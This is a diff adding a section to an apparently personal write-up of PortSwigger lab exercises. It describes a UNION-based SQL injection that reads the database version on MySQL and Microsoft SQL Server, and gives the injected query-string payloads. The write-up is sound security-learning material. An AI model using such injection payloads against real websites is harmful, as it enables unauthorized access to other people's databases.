@@ -56,6 +56,25 @@
 
 ![image](https://github.com/NANDITHA90/PortSwigger-LABS/assets/85455463/494d7050-eec0-4d58-945c-002f270f78af)
 
+***
+# LAB - 4 
+## SQL injection attack, querying the database type and version on MySQL and Microsoft
+
+- Using a UNION attack to retrieve the results from an injected query.
+
+- To solve the lab, displaying the database version string.
+
+**(a)** First we have to check the number of columns and string match :
+
+  - `category=Lifestyle+union+select+null,'a'--`
+
+![image](https://github.com/NANDITHA90/PortSwigger-LABS/assets/85455463/0ff5ebb8-ec39-4d57-b2f2-0c7425c031f8)
+
+**(b)** Then we give `select @@version` for MySQL and Microsoft version and `%23` for `#` to comment out.
+
+  - category=Lifestyle'+union+select+null,@@version%23
+
+![image](https://github.com/NANDITHA90/PortSwigger-LABS/assets/85455463/73e00447-0bca-4be4-a607-7f222b5087a7)
 
 
 # LAB - 7 
